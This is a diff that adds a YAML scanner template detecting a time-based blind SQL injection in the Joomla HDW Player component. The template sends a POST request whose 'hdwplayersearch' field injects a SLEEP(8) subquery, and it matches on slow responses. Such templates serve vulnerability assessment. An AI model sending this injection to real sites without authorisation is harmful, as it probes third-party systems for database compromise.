@@ -1,0 +1,25 @@
+id: jaeles-joomla-sqli-hdwplayer-01
+name: Joomla SQL Injection 01
+severity: high
+tags:
+- common
+- sqli
+- jaeles
+references:
+- https://www.exploit-db.com/exploits/48242
+info:
+  imported-from: jaeles
+requests:
+- method: POST
+  path:
+  - /index.php
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+    Content-Type: application/x-www-form-urlencoded; charset=utf-8
+  body: option=com_hdwplayer&view=search&hdwplayersearch=')+AND+(SELECT+6495+FROM+(SELECT(SLEEP(8)))IAul)--+vYqM
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - ((status_code == 200) && (duration > 8))
